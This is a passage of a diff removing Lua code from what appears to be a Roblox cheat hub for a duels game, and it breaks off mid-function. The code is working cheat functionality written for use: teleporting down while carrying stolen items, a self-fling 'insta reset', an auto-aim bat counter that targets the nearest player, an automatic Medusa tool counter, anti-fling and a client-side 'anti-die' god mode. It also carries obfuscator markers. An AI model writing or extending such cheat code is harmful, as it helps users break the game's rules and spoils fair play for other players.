-    if _G._VexDuelsTPDownRuntime and _G._VexDuelsTPDownRuntime.Destroy then
-        pcall(_G._VexDuelsTPDownRuntime.Destroy)
-    end
-
-    local _conns = {}
-    local function hubConnect(signal, handler)
-        local c = signal:Connect(handler)
-        _conns[#_conns + 1] = c
-        return c
-    end
-
-    _G._VynxTPDownMode = (_G._VynxTPDownMode == "half") and "half" or "full"
-
-    local function isCarrying(char)
-        if _G._CandyIsCarrying then
-            local ok, res = pcall(_G._CandyIsCarrying, char)
-            if ok then return res == true end
-        end
-        if not char then return false end
-        if LP:GetAttribute("Stealing") == true or char:GetAttribute("Stealing") == true then return true end
-        for _, child in ipairs(char:GetChildren()) do
-            if child:IsA("Tool") then
-                local n = child.Name:lower()
-                if not (n:find("bat") or n:find("slap")) then return true end
-            end
-        end
-        return false
-    end
-
-    local function _runTPDownHalf()
-        pcall(function()
-            local c = LP.Character; if not c then return end
-            local hrp = c:FindFirstChild("HumanoidRootPart"); if not hrp then return end
-            local hum = c:FindFirstChildOfClass("Humanoid"); if not hum then return end
-            local rp = RaycastParams.new()
-            rp.FilterDescendantsInstances = {c}
-            rp.FilterType = Enum.RaycastFilterType.Exclude
-            local hit = workspace:Raycast(hrp.Position, Vector3.new(0, -500, 0), rp)
-            if hit then
-                hrp.AssemblyLinearVelocity = Vector3.zero
-                hrp.AssemblyAngularVelocity = Vector3.zero
-                local hh = hum.HipHeight or 2
-                local hy = hrp.Size.Y / 2
-                hrp.CFrame = CFrame.new(hit.Position.X, hit.Position.Y + hh + hy + (TP_DOWN_OFFSET or 0.1), hit.Position.Z)
-                hrp.AssemblyLinearVelocity = Vector3.zero
-            end
-        end)
-    end
-
-    local function _runTPDownFull()
-        pcall(function()
-            local c = LP.Character; if not c then return end
-            local hrp = c:FindFirstChild("HumanoidRootPart"); if not hrp then return end
-            hrp.CFrame = CFrame.new(hrp.Position.X, -7.00, hrp.Position.Z)
-                * CFrame.Angles(0, select(2, hrp.CFrame:ToEulerAnglesYXZ()), 0)
-            hrp.AssemblyLinearVelocity = Vector3.zero
-        end)
-    end
-
-    local function runTPDown()
-        if _G._VynxTPDownMode == "half" then _runTPDownHalf() else _runTPDownFull() end
-    end
-
-    hubConnect(RunService.Heartbeat, LPH_NO_VIRTUALIZE(function()
-        if _G._VynxAutoTPDownEnabled ~= true then return end
-        local char = LP.Character; if not char then return end
-        if not isCarrying(char) then return end
-        local root = char:FindFirstChild("HumanoidRootPart"); if not root then return end
-        local rp = RaycastParams.new()
-        rp.FilterDescendantsInstances = {char}
-        rp.FilterType = Enum.RaycastFilterType.Exclude
-        local hit = workspace:Raycast(root.Position, Vector3.new(0, -2000, 0), rp)
-        if not hit then return end
-        local trigger = tonumber(_G._VynxAutoTPDownHeightTrigger) or 20
-        if root.Position.Y - hit.Position.Y > trigger then runTPDown() end
-    end))
-
-    _G._VynxRunTPDown    = runTPDown
-    _G._AdaptRunTPDown   = runTPDown
-    _G._VynxSetTPDownMode = function(m)
-        _G._VynxTPDownMode = (m == "half") and "half" or "full"
-        return _G._VynxTPDownMode
-    end
-    _G._AdaptSetTpMode   = _G._VynxSetTPDownMode
-
-    _G._AdaptAutoTP = setmetatable({}, {
-        __index = function(_, k)
-            if k == "enabled" then return _G._VynxAutoTPDownEnabled == true end
-            if k == "height" then return tonumber(_G._VynxAutoTPDownHeightTrigger) or 20 end
-            return nil
-        end,
-        __newindex = function(_, k, v)
-            if k == "enabled" then _G._VynxAutoTPDownEnabled = (v == true)
-            elseif k == "height" then _G._VynxAutoTPDownHeightTrigger = tonumber(v) or 20 end
-        end,
-    })
-    _G._AdaptStartAutoTP = function() _G._VynxAutoTPDownEnabled = true end
-    _G._AdaptStopAutoTP  = function() _G._VynxAutoTPDownEnabled = false end
-
-    _G._VexDuelsTPDownRuntime = {
-        Destroy = function()
-            for _, c in ipairs(_conns) do pcall(function() c:Disconnect() end) end
-            _conns = {}
-            _G._VexDuelsTPDownRuntime = nil
-        end,
-    }
-end)()
-
-;(function()
-
-    local LP = LocalPlayer
-
-    _G._AceInstaResetState = _G._AceInstaResetState or {}
-    local aceInstaResetState = _G._AceInstaResetState
-    for _, connection in ipairs(aceInstaResetState.connections or {}) do
-        pcall(function() connection:Disconnect() end)
-    end
-    if aceInstaResetState.cameraConnection then
-        pcall(function() aceInstaResetState.cameraConnection:Disconnect() end)
-        aceInstaResetState.cameraConnection = nil
-    end
-    aceInstaResetState.connections = {}
-    aceInstaResetState.busy = false
-    aceInstaResetState.busyAt = 0
-    aceInstaResetState.queued = false
-    aceInstaResetState.queuedUntil = 0
-    aceInstaResetState.token = 0
-    aceInstaResetState.cameraHeld = false
-    aceInstaResetState.cameraHeldAt = 0
-    aceInstaResetState.wantDie = nil
-    aceInstaResetState.wantFling = nil
-    aceInstaResetState.suspendAt = nil
-    aceInstaResetState.speed = tonumber(aceInstaResetState.speed) or 1000000
-
-    local ACE_RESET_HOLD = 1.5
-    local ACE_RESET_FALLBACK = 1.2
-    local ACE_RESET_WAIT = 8
-    local aceResetStepOk, aceResetStepSignal = pcall(function() return RunService.PreSimulation end)
-    local aceResetStep = (aceResetStepOk and aceResetStepSignal) or RunService.Heartbeat
-
-    local function aceResetTrack(connection)
-        table.insert(aceInstaResetState.connections, connection)
-        return connection
-    end
-    local function aceResetFlingApi()
-        return _G._AceAntiFling or _G._CandyAntiFling
-    end
-    local function aceResetSyncGuardVisuals()
-        if VisualSetters and VisualSetters.AntiDie then
-            pcall(VisualSetters.AntiDie, _G._VynxAntiDie == true)
-        end
-        local AG = _G._AceGuards or _G._CandyGuards
-        if not AG then return end
-        if AG.tglDie and AG.tglDie.SetVisual and type(AG.DieIsOn) == "function" then
-            pcall(AG.tglDie.SetVisual, AG.DieIsOn())
-        end
-        if AG.tglFling and AG.tglFling.SetVisual and type(AG.FlingIsOn) == "function" then
-            pcall(AG.tglFling.SetVisual, AG.FlingIsOn())
-        end
-    end
-
-    local function aceResetSuspendGuards()
-        if _G._VynxAntiDie == true then
-            aceInstaResetState.wantDie = true
-            _G._VynxAntiDie = false
-        end
-
-        local antiDie = _G._CandyAntiDie
-        if antiDie and antiDie.enabled then
-            aceInstaResetState.wantDie = true
-            if type(_G.stopAntiDie) == "function" then pcall(_G.stopAntiDie) else antiDie.enabled = false end
-        end
-        local antiFling = aceResetFlingApi()
-        if antiFling and type(antiFling.IsEnabled) == "function" and antiFling.IsEnabled() then
-            aceInstaResetState.wantFling = true
-            pcall(antiFling.SetEnabled, false)
-        end
-        if _G._AdaptAntiDie and _G._AdaptAntiDie.enabled and type(_G._AdaptStopAntiDie) == "function" then
-            pcall(_G._AdaptStopAntiDie)
-        end
-        if _G._CandyAntiVoid and type(_G._CandyAntiVoid.Suspend) == "function" then
-            pcall(_G._CandyAntiVoid.Suspend, 6)
-        end
-        aceInstaResetState.suspendAt = os.clock()
-        aceResetSyncGuardVisuals()
-        return {
-            antiDie   = aceInstaResetState.wantDie == true,
-            antiFling = aceInstaResetState.wantFling == true,
-        }
-    end
-
-    local function aceResetRestoreGuards(restore)
-        local wantDie = aceInstaResetState.wantDie == true or (restore and restore.antiDie == true) or false
-        local wantFling = aceInstaResetState.wantFling == true or (restore and restore.antiFling == true) or false
-
-        aceInstaResetState.suspendAt = nil
-        local flingApi = aceResetFlingApi()
-        if wantFling and flingApi and type(flingApi.SetEnabled) == "function" then pcall(flingApi.SetEnabled, true) end
-        if wantDie then
-            _G._VynxAntiDie = true
-            if type(_G.startAntiDie) == "function" then pcall(_G.startAntiDie)
-            elseif _G._CandyAntiDie then _G._CandyAntiDie.enabled = true end
-        end
-        aceResetSyncGuardVisuals()
-    end
-
-    local function aceResetHoldCamera(oldCharacter)
-        local camera = workspace.CurrentCamera
-        if not camera then return end
-        if aceInstaResetState.cameraHeld and (os.clock() - (aceInstaResetState.cameraHeldAt or 0)) < 5 then return end
-        aceInstaResetState.cameraHeld = true
-        aceInstaResetState.cameraHeldAt = os.clock()
-        local heldCFrame, heldFocus = camera.CFrame, camera.Focus
-        local function aceResetReleaseCamera(newCharacter)
-            if aceInstaResetState.cameraConnection then
-                pcall(function() aceInstaResetState.cameraConnection:Disconnect() end)
-                aceInstaResetState.cameraConnection = nil
-            end
-            local active = workspace.CurrentCamera or camera
-            if active then
-                pcall(function()
-                    active.CameraType = Enum.CameraType.Custom
-                    local humanoid = newCharacter and newCharacter:FindFirstChildOfClass("Humanoid")
-                    if humanoid then active.CameraSubject = humanoid end
-                end)
-            end
-            aceInstaResetState.cameraHeld = false
-        end
-        pcall(function()
-            camera.CameraType = Enum.CameraType.Scriptable
-            camera.CFrame = heldCFrame
-            camera.Focus = heldFocus
-        end)
-        aceInstaResetState.cameraConnection = RunService.RenderStepped:Connect(LPH_NO_VIRTUALIZE(function()
-            if workspace.CurrentCamera ~= camera then return end
-            camera.CameraType = Enum.CameraType.Scriptable
-            camera.CFrame = heldCFrame
-            camera.Focus = heldFocus
-        end))
-        task.spawn(function()
-            local elapsed = 0
-            while LP.Character == oldCharacter and elapsed < 3 do elapsed = elapsed + task.wait() end
-            local replacement = LP.Character
-            if replacement == oldCharacter then replacement = nil end
-            aceResetReleaseCamera(replacement)
-            if not replacement then return end
-            local humanoid = replacement:FindFirstChildOfClass("Humanoid") or replacement:WaitForChild("Humanoid", 3)
-            local active = workspace.CurrentCamera
-            if active then
-                pcall(function()
-                    active.CameraType = Enum.CameraType.Custom
-                    if humanoid then active.CameraSubject = humanoid end
-                end)
-            end
-        end)
-    end
-
-    local function aceResetFling(character)
-        local root = character and character:FindFirstChild("HumanoidRootPart")
-        if not (root and root:IsA("BasePart")) then return false end
-        local humanoid = character:FindFirstChildOfClass("Humanoid")
-        if humanoid then
-            pcall(function()
-                humanoid:SetStateEnabled(Enum.HumanoidStateType.Dead, true)
-                humanoid.BreakJointsOnDeath = true
-                humanoid.PlatformStand = true
-                humanoid:ChangeState(Enum.HumanoidStateType.Freefall)
-            end)
-        end
-        local velocity = Vector3.new(0, math.clamp(aceInstaResetState.speed, 1000, 10000000), 0)
-        local function aceResetPulse()
-            if not root.Parent then return false end
-            return (pcall(function()
-                root.AssemblyAngularVelocity = Vector3.zero
-                root.AssemblyLinearVelocity = velocity
-            end))
-        end
-        if not aceResetPulse() then return false end
-        task.spawn(function()
-            local elapsed = 0
-            while elapsed < ACE_RESET_HOLD do
-                elapsed = elapsed + aceResetStep:Wait()
-                if not root.Parent then return end
-                if LP.Character ~= character then return end
-                aceResetPulse()
-            end
-        end)
-        return true
-    end
-
-    local function aceResetHardKill(character)
-        local hum = character and character:FindFirstChildOfClass("Humanoid")
-        if not hum then return end
-        pcall(function()
-            hum.PlatformStand = false
-            hum:SetStateEnabled(Enum.HumanoidStateType.Dead, true)
-            hum:SetStateEnabled(Enum.HumanoidStateType.Ragdoll, true)
-            hum:SetStateEnabled(Enum.HumanoidStateType.FallingDown, true)
-            hum.BreakJointsOnDeath = true
-            if hum.MaxHealth == math.huge or hum.MaxHealth <= 0 then hum.MaxHealth = 100 end
-            hum.Health = 0
-        end)
-        pcall(function() character:BreakJoints() end)
-    end
-
-    local aceInstaReset
-    local function aceResetQueue()
-        aceInstaResetState.queued = true
-        aceInstaResetState.queuedUntil = os.clock() + 12
-    end
-
-    aceInstaReset = function()
-        local character = LP.Character
-        local humanoid = character and character:FindFirstChildOfClass("Humanoid")
-        local root = character and character:FindFirstChild("HumanoidRootPart")
-        if not (character and humanoid and root and root:IsA("BasePart")) then aceResetQueue(); return end
-        if aceInstaResetState.busy and (os.clock() - (aceInstaResetState.busyAt or 0)) < 5 then return end
-        aceInstaResetState.busy = true
-        aceInstaResetState.busyAt = os.clock()
-        aceInstaResetState.token = aceInstaResetState.token + 1
-        local token = aceInstaResetState.token
-        local restore = aceResetSuspendGuards()
-        task.spawn(function()
-            aceResetHoldCamera(character)
-            if not aceResetFling(character) then aceResetHardKill(character) end
-            local elapsed = 0
-            while LP.Character == character and elapsed < ACE_RESET_FALLBACK do elapsed = elapsed + task.wait() end
-            if LP.Character == character then
-                local hum = character:FindFirstChildOfClass("Humanoid")
-                if hum and hum.Health > 0 then aceResetHardKill(character) end
-            end
-            local waited = 0
-            while LP.Character == character and waited < ACE_RESET_WAIT do waited = waited + task.wait() end
-            if aceInstaResetState.token ~= token then return end
-            aceInstaResetState.busy = false
-            aceResetRestoreGuards(restore)
-        end)
-    end
-
-    aceResetTrack(aceResetStep:Connect(function()
-        local st = aceInstaResetState
-        if not (st.wantDie or st.wantFling) then return end
-        if st.busy and (os.clock() - (st.busyAt or 0)) < 10 then return end
-        if (os.clock() - (st.suspendAt or 0)) < 12 then return end
-        st.busy = false
-        aceResetRestoreGuards(nil)
-    end))
-
-    aceResetTrack(LP.CharacterAdded:Connect(function(character)
-        if not aceInstaResetState.queued then return end
-        if os.clock() > (aceInstaResetState.queuedUntil or 0) then aceInstaResetState.queued = false; return end
-        aceInstaResetState.queued = false
-        task.spawn(function()
-            local humanoid = character:FindFirstChildOfClass("Humanoid") or character:WaitForChild("Humanoid", 5)
-            local root = character:FindFirstChild("HumanoidRootPart") or character:WaitForChild("HumanoidRootPart", 5)
-            task.wait(0.15)
-            if humanoid and root and humanoid.Health > 0 and LP.Character == character then aceInstaReset() end
-        end)
-    end))
-
-    _G._AceInstaReset   = aceInstaReset
-    _G._CandyInstaReset = aceInstaReset
-    _G.VynxDoInstaReset = aceInstaReset
-
-    _G._AceInstaResetTune = function(speed)
-        local parsed = tonumber(speed)
-        if parsed then aceInstaResetState.speed = math.clamp(math.abs(parsed), 1000, 10000000) end
-        return aceInstaResetState.speed
-    end
-    _G._CandyInstaResetTune = _G._AceInstaResetTune
-end)()
-
-;(function()
-
-    local LP = LocalPlayer
-
-    if _G._VexDuelsCountersRuntime and _G._VexDuelsCountersRuntime.Destroy then
-        pcall(_G._VexDuelsCountersRuntime.Destroy)
-    end
-
-    local _conns = {}
-    local function hubConnect(signal, handler)
-        local c = signal:Connect(handler)
-        _conns[#_conns + 1] = c
-        return c
-    end
-
-    local batApi = { Enabled = false, Connection = nil }
-    if _G.VX7BatCounter and type(_G.VX7BatCounter.Stop) == "function" then
-        pcall(_G.VX7BatCounter.Stop)
-    end
-    _G._VezyBatCounterOn = false
-    local batDebounce = false
-    local batLastTrigger = 0
-    local BAT_TRIGGER_COOLDOWN = 0.1
-    local BAT_NAMES = {
-        "Bat", "Slap", "Iron Slap", "Gold Slap", "Diamond Slap", "Emerald Slap",
-        "Ruby Slap", "Dark Matter Slap", "Flame Slap", "Nuclear Slap",
-        "Galaxy Slap", "Glitched Slap",
-    }
-
-    local function batFind()
-        local char = LP.Character
-        if not char then return nil end
-        local backpack = LP:FindFirstChildOfClass("Backpack")
-        for _, name in ipairs(BAT_NAMES) do
-            local tool = char:FindFirstChild(name) or (backpack and backpack:FindFirstChild(name))
-            if tool then return tool end
-        end
-        for _, tool in ipairs(char:GetChildren()) do
-            if tool:IsA("Tool") and tool.Name:lower():find("bat") then return tool end
-        end
-        if backpack then
-            for _, tool in ipairs(backpack:GetChildren()) do
-                if tool:IsA("Tool") and tool.Name:lower():find("bat") then return tool end
-            end
-        end
-        return nil
-    end
-
-    local function batNearest(fromPosition)
-        local best, bestDistance = nil, math.huge
-        for _, player in ipairs(Players:GetPlayers()) do
-            if player ~= LP and player.Character then
-                local root = player.Character:FindFirstChild("HumanoidRootPart")
-                local hum = player.Character:FindFirstChildOfClass("Humanoid")
-                if root and hum and hum.Health > 0 then
-                    local distance = (root.Position - fromPosition).Magnitude
-                    if distance < bestDistance then
-                        bestDistance = distance
-                        best = player
-                    end
-                end
-            end
-        end
-        return best
-    end
-
-    local function batTrigger()
-        if not batApi.Enabled or batDebounce then return end
-        local now = os.clock()
-        if now - batLastTrigger < BAT_TRIGGER_COOLDOWN then return end
-        batDebounce = true
-        batLastTrigger = now
-        task.spawn(function()
-            local char = LP.Character
-            local root = char and char:FindFirstChild("HumanoidRootPart")
-            local hum = char and char:FindFirstChildOfClass("Humanoid")
-            if not char or not root or not hum then batDebounce = false; return end
-            local victim = batNearest(root.Position)
-            if not victim then batDebounce = false; return end
-            local tool = batFind()
-            if tool then
-                if tool.Parent ~= char then
-                    pcall(function() hum:EquipTool(tool) end)
-                end
-                task.wait(0.02)
-            end
-            char = LP.Character
-            root = char and char:FindFirstChild("HumanoidRootPart")
-            hum = char and char:FindFirstChildOfClass("Humanoid")
-            local victimChar = victim.Character
-            local victimRoot = victimChar and victimChar:FindFirstChild("HumanoidRootPart")
-            if not char or not root or not hum or not victimRoot then batDebounce = false; return end
-            hum.AutoRotate = false
-            local victimPosition = victimRoot.Position
-            local lookAt = Vector3.new(victimPosition.X, root.Position.Y, victimPosition.Z)
-            if (lookAt - root.Position).Magnitude > 0.001 then
-                pcall(function()
-                    root.RotVelocity = Vector3.zero
-                    root.AssemblyAngularVelocity = Vector3.zero
-                    root.CFrame = CFrame.lookAt(root.Position, lookAt)
-                end)
-            end
-            task.wait(0.03)
-            local swing = batFind()
-            if swing and swing.Parent == char then
-                pcall(function()
-                    swing:Activate()
-                    local remote = swing:FindFirstChildWhichIsA("RemoteEvent")
-                    if remote then remote:FireServer() end
-                end)
-            end
-            task.wait(0.2)
-            if root and root.Parent then
-                root.RotVelocity = Vector3.zero
-                root.AssemblyAngularVelocity = Vector3.zero
-            end
-            if hum and hum.Parent and not (autoBatToggled == true or _G._VezyBatAimbotOn == true) then
-                hum.AutoRotate = true
-            end
-            batDebounce = false
-        end)
-    end
-
-    function batApi.Start()
-        batApi.Enabled = true
-        if batApi.Connection then return end
-        local wasRagdolled = false
-        batApi.Connection = RunService.Heartbeat:Connect(LPH_NO_VIRTUALIZE(function()
-            if not batApi.Enabled then wasRagdolled = false; return end
-            local char = LP.Character
-            local hum = char and char:FindFirstChildOfClass("Humanoid")
-            if not hum then wasRagdolled = false; return end
-            local ragdolled = hum:GetState() == Enum.HumanoidStateType.Physics
-            if ragdolled and not wasRagdolled and not batDebounce then batTrigger() end
-            wasRagdolled = ragdolled
-        end))
-    end
-    function batApi.Stop()
-        batApi.Enabled = false
-        batDebounce = false
-        if batApi.Connection then
-            batApi.Connection:Disconnect()
-            batApi.Connection = nil
-        end
-    end
-    function batApi.SetEnabled(on)
-        if on then batApi.Start() else batApi.Stop() end
-    end
-
-    _G.VezyStartBatCounter = function()
-        _G._VezyBatCounterOn = true
-        if BC then BC.enabled = true end
-        batApi.Start()
-    end
-    _G.VezyStopBatCounter = function()
-        _G._VezyBatCounterOn = false
-        if BC then BC.enabled = false end
-        batApi.Stop()
-    end
-    _G.VX7BatCounter = batApi
-
-    local MEDUSA_COOLDOWN, medusaLastUsed = 25, 0
-    local medusaDebounce = false
-    local medusaAnchorConns = {}
-
-    local function findMedusa()
-        local char = LP.Character; if not char then return nil end
-        for _, tool in ipairs(char:GetChildren()) do
-            if tool:IsA("Tool") then
-                local tn = tool.Name:lower()
-                if tn:find("medusa") or tn:find("head") or tn:find("stone") then return tool end
-            end
-        end
-        local bp = LP:FindFirstChild("Backpack")
-        if bp then
-            for _, tool in ipairs(bp:GetChildren()) do
-                if tool:IsA("Tool") then
-                    local tn = tool.Name:lower()
-                    if tn:find("medusa") or tn:find("head") or tn:find("stone") then return tool end
-                end
-            end
-        end
-        return nil
-    end
-
-    local function useMedusaCounter()
-        if medusaDebounce then return end
-        if tick() - medusaLastUsed < MEDUSA_COOLDOWN then return end
-        local char = LP.Character; if not char then return end
-        medusaDebounce = true
-        local med = findMedusa()
-        if not med then medusaDebounce = false; return end
-        if med.Parent ~= char then
-            local hum2 = char:FindFirstChildOfClass("Humanoid")
-            if hum2 then pcall(function() hum2:EquipTool(med) end) end
-        end
-        pcall(function() med:Activate() end)
-        medusaLastUsed = tick()
-        medusaDebounce = false
-    end
-
-    local function _stopMedusaCounter()
-        for _, c in pairs(medusaAnchorConns) do pcall(function() c:Disconnect() end) end
-        medusaAnchorConns = {}
-    end
-
-    local function _setupMedusaCounter(char)
-        _stopMedusaCounter()
-        char = char or LP.Character
-        if not char then return end
-        local function onAnchorChanged(part)
-            return part:GetPropertyChangedSignal("Anchored"):Connect(function()
-                if medusaCounterEnabled and part.Anchored and part.Transparency == 1 then useMedusaCounter() end
-            end)
-        end
-        for _, part in ipairs(char:GetDescendants()) do
-            if part:IsA("BasePart") then table.insert(medusaAnchorConns, onAnchorChanged(part)) end
-        end
-        table.insert(medusaAnchorConns, char.DescendantAdded:Connect(function(part)
-            if part:IsA("BasePart") then table.insert(medusaAnchorConns, onAnchorChanged(part)) end
-        end))
-    end
-
-    setupMedusaCounter = _setupMedusaCounter
-    stopMedusaCounter  = _stopMedusaCounter
-
-    hubConnect(LP.CharacterAdded, function(char)
-        task.wait(0.3)
-        if medusaCounterEnabled then _setupMedusaCounter(char) end
-    end)
-
-    _G._AdaptStartMedusaCounter = function()
-        medusaCounterEnabled = true
-        _setupMedusaCounter(LP.Character)
-    end
-    _G._AdaptStopMedusaCounter = function()
-        medusaCounterEnabled = false
-        _stopMedusaCounter()
-    end
-    _G._AdaptMedusaCounterOn = function() return medusaCounterEnabled end
-    _G._AdaptStartBatCounter = _G.VezyStartBatCounter
-    _G._AdaptStopBatCounter  = _G.VezyStopBatCounter
-
-    _G._VexDuelsCountersRuntime = {
-        Destroy = function()
-            batApi.Stop()
-            _stopMedusaCounter()
-            for _, c in ipairs(_conns) do pcall(function() c:Disconnect() end) end
-            _conns = {}
-            _G._VexDuelsCountersRuntime = nil
-        end,
-    }
-
-    if medusaCounterEnabled then _setupMedusaCounter(LP.Character) end
-    if _G._VezyBatCounterOn or (BC and BC.enabled) then _G.VezyStartBatCounter() end
-end)()
-
-;(function()
-
-    local LP = LocalPlayer
-
-    if _G._VexDuelsGuardsRuntime and _G._VexDuelsGuardsRuntime.Destroy then
-        pcall(_G._VexDuelsGuardsRuntime.Destroy)
-    end
-
-    local _conns = {}
-    local function hubConnect(signal, handler)
-        local c = signal:Connect(handler)
-        _conns[#_conns + 1] = c
-        return c
-    end
-
-    local function dropActive()
-        local d = _G._AdaptDrop
-        return (d and d.active == true) or false
-    end
-    local function aimActive()
-        return autoBatToggled == true or _G._VezyBatAimbotOn == true
-            or desyncEnabled == true
-    end
-    local function autoPlayActive()
-        if _G._VexDuelsAutoPathActive then
-            local ok, active = pcall(_G._VexDuelsAutoPathActive)
-            if ok then return active == true end
-        end
-        return false
-    end
-
-    do
-        _G._AceAntiFlingState = _G._AceAntiFlingState or {}
-        local st = _G._AceAntiFlingState
-        if st.connection then
-            pcall(function() st.connection:Disconnect() end)
-            st.connection = nil
-        end
-        st.threshold = tonumber(st.threshold) or 80
-        st.spinThreshold = tonumber(st.spinThreshold) or 40
-        local DRIVE_GRACE = 0.3
-
-        local function hubSpeedLive()
-            local live = _G._RaVeLiveSpeed
-            if type(live) ~= "table" then return false end
-            local stamp, speed = tonumber(live.t), tonumber(live.v)
-            if not stamp or not speed or speed <= 0 then return false end
-            return (os.clock() - stamp) <= DRIVE_GRACE
-        end
-        local function isHubMover(child)
-            local name = child.Name
-            if not (name:match("^Ace") or name:match("^Candy") or name:match("^RaVe")
-                or name:match("^VlonE") or name:match("^Vilon") or name:match("^Kawatan")
-                or name:match("^InfJump")) then
-                return false
-            end
-            if child:IsA("LinearVelocity") then
-                if child.Enabled == false then return false end
-                local ok, magnitude = pcall(function()
-                    local mode = child.VelocityConstraintMode
-                    if mode == Enum.VelocityConstraintMode.Vector then
-                        return child.VectorVelocity.Magnitude
-                    elseif mode == Enum.VelocityConstraintMode.Line then
-                        return math.abs(child.LineVelocity)
-                    end
-                    return child.PlaneVelocity.Magnitude
-                end)
-                return ok and (tonumber(magnitude) or 0) > 1
-            end
-            return child:IsA("BodyVelocity") or child:IsA("BodyPosition") or child:IsA("BodyGyro")
-                or child:IsA("AlignPosition") or child:IsA("AlignOrientation")
-                or child:IsA("AngularVelocity") or child:IsA("VectorForce")
-        end
-        local function hubMoverActive(root)
-            for _, child in ipairs(root:GetChildren()) do
-                local ok, active = pcall(isHubMover, child)
-                if ok and active then return true end
-            end
-            return false
-        end
-
-        st.connection = hubConnect(RunService.Heartbeat, LPH_NO_VIRTUALIZE(function()
-            if _G._VynxAntiFling ~= true then return end
-            local character = LP.Character
-            local root = character and character:FindFirstChild("HumanoidRootPart")
-            if not root then return end
-            local humanoid = character:FindFirstChildOfClass("Humanoid")
-            if humanoid and (humanoid.Health <= 0 or humanoid.SeatPart) then return end
-            if dropActive() or aimActive() or autoPlayActive() then return end
-            if hubSpeedLive() or hubMoverActive(root) then return end
-            local velocity = root.AssemblyLinearVelocity
-            local flat = Vector3.new(velocity.X, 0, velocity.Z)
-            if flat.Magnitude > st.threshold then
-                pcall(function()
-                    root.AssemblyLinearVelocity = Vector3.new(0, velocity.Y, 0)
-                    root.AssemblyAngularVelocity = Vector3.zero
-                end)
-                return
-            end
-            if root.AssemblyAngularVelocity.Magnitude > st.spinThreshold then
-                pcall(function() root.AssemblyAngularVelocity = Vector3.zero end)
-            end
-        end))
-
-        _G._AceAntiFling = {
-            SetEnabled = function(enabled)
-                _G._VynxAntiFling = enabled ~= false
-                if VisualSetters and VisualSetters.AntiFling then
-                    pcall(VisualSetters.AntiFling, _G._VynxAntiFling)
-                end
-            end,
-            IsEnabled = function() return _G._VynxAntiFling == true end,
-            SetThreshold = function(v) st.threshold = tonumber(v) or st.threshold end,
-            SetSpinThreshold = function(v) st.spinThreshold = tonumber(v) or st.spinThreshold end,
-            Destroy = function()
-                if st.connection then st.connection:Disconnect(); st.connection = nil end
-                _G._VynxAntiFling = false
-            end,
-        }
-        _G._CandyAntiFling = _G._AceAntiFling
-    end
-
-    local startAntiDie, stopAntiDie
-    do
-        local AntiDie = _G._CandyAntiDie
-        if AntiDie then
-            pcall(function() if AntiDie.loop then AntiDie.loop:Disconnect() end end)
-            pcall(function() if AntiDie.healthConn then AntiDie.healthConn:Disconnect() end end)
-            pcall(function() if AntiDie.charConn then AntiDie.charConn:Disconnect() end end)
-        end
-        AntiDie = {
-            enabled = false, loop = nil, healthConn = nil, charConn = nil,
-            lastHealTime = 0, invincibleUntil = 0,
-            config = { healthThreshold = 50, invincibilityFrames = 0.75,
-                fallDamageProtection = false, ragdollProtection = true, autoRevive = true },
-        }
-
-        local function _adSuperHeal(hum)
-            if not hum or not hum.Parent then return end
-            local maxHealth = hum.MaxHealth or 100
-            if maxHealth <= 0 or maxHealth == math.huge then maxHealth = 100 end
-            pcall(function()
-                hum.Health = maxHealth
-                if hum.MaxHealth < maxHealth then hum.MaxHealth = maxHealth end
-            end)
-            AntiDie.invincibleUntil = tick() + AntiDie.config.invincibilityFrames
-            AntiDie.lastHealTime = tick()
-            pcall(function()
-                local char = hum.Parent
-                if not char then return end
-                for _, child in ipairs(char:GetChildren()) do
-                    if child:IsA("NumberValue") then
-                        local name = child.Name:lower()
-                        if name:find("health") or name:find("hp") or name:find("life") then child.Value = maxHealth end
-                    end
-                    if child:IsA("BoolValue") and child.Name:lower():find("dead") then child.Value = false end
-                end
-            end)
-        end
-
-        local function _adPreventDamage(root, hum)
-            if not hum then return end
-            if hum.Health < (hum.MaxHealth or 100) then _adSuperHeal(hum) end
-            if tick() < AntiDie.invincibleUntil then
-                if hum.Health < (hum.MaxHealth or 100) then hum.Health = hum.MaxHealth or 100 end
-            end
-            if AntiDie.config.ragdollProtection then
-                local state = hum:GetState()
-                if state == Enum.HumanoidStateType.Physics or state == Enum.HumanoidStateType.Ragdoll
-                    or state == Enum.HumanoidStateType.FallingDown or state == Enum.HumanoidStateType.Dead then
-                    pcall(function()
-                        hum:ChangeState(Enum.HumanoidStateType.GettingUp)
-                        hum:ChangeState(Enum.HumanoidStateType.Running)
-                    end)
-                    _adSuperHeal(hum)
-                    if root then pcall(function() root.AssemblyAngularVelocity = Vector3.zero end) end
-                end
-            end
-            if hum.Health <= 0 then
-                _adSuperHeal(hum)
-                pcall(function()
-                    hum:ChangeState(Enum.HumanoidStateType.GettingUp)
-                    hum:ChangeState(Enum.HumanoidStateType.Running)
-                end)
-                if root then
-                    pcall(function()
-                        root.CFrame = CFrame.new(root.Position + Vector3.new(0, 2, 0))
-                        root.AssemblyLinearVelocity = Vector3.zero
-                    end)
-                end
-            end
-        end
-
-        local function _adAutoRevive()
-            if not AntiDie.config.autoRevive then return end
-            local char = LP.Character
-            if not char then return end
-            local hum = char:FindFirstChildOfClass("Humanoid")
-            local root = char:FindFirstChild("HumanoidRootPart")
-            if not hum then return end
-            if hum.Health <= 0 then
-                _adSuperHeal(hum)
-                pcall(function()
-                    hum:ChangeState(Enum.HumanoidStateType.GettingUp)
-                    hum:ChangeState(Enum.HumanoidStateType.Running)
-                end)
-                if root then
-                    pcall(function()
-                        root.CFrame = CFrame.new(root.Position + Vector3.new(0, 3, 0))
-                        root.AssemblyLinearVelocity = Vector3.zero
-                    end)
-                end
-            end
-        end
-
-        local function _adAttachHealth(char)
-            if AntiDie.healthConn then AntiDie.healthConn:Disconnect(); AntiDie.healthConn = nil end
-            local hum = char and char:FindFirstChildOfClass("Humanoid")
-            if not hum then hum = char and char:WaitForChild("Humanoid", 3) end
-            if not hum then return end
-            AntiDie.healthConn = hum:GetPropertyChangedSignal("Health"):Connect(function()
-                if not AntiDie.enabled then return end
-                if hum.Health < (hum.MaxHealth or 100) then _adSuperHeal(hum) end
-                if hum.Health <= 0 then _adAutoRevive() end
-            end)
-            if hum.Health < (hum.MaxHealth or 100) then _adSuperHeal(hum) end
-        end
-
-        startAntiDie = function()
-            _G._VynxAntiDie = true
-            if AntiDie.enabled and AntiDie.loop then return end
-            AntiDie.enabled = true
-            if AntiDie.loop then AntiDie.loop:Disconnect(); AntiDie.loop = nil end
